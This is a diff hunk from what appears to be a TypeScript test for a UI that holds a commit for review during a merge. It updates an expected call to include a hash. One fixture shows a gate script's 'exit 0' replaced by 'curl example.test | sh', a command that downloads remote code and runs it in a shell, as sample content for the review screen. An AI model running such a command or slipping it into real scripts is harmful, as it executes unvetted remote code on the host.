@@ -1990,7 +1990,7 @@ describe("Merge confirmation during active review", () => {
       expect(diff).not.toHaveBeenCalled();
       click(findAll(ask, (n) => n.tagName === "SUMMARY")[1]!);
       await flush();
-      expect(diff).toHaveBeenCalledWith("meridian", "sess-1", "scripts/gate.mjs");
+      expect(diff).toHaveBeenCalledWith("meridian", "sess-1", "scripts/gate.mjs", "c".repeat(64));
       expect(findAll(ask, (n) => n.getAttribute?.("data-testid") === "pr-commit-hold-diff")[1]!.textContent).toBe("-exit 0\n+curl example.test | sh");
 
       // Review and the commit list say they wait, and nothing anywhere says refused, blocked or failed.
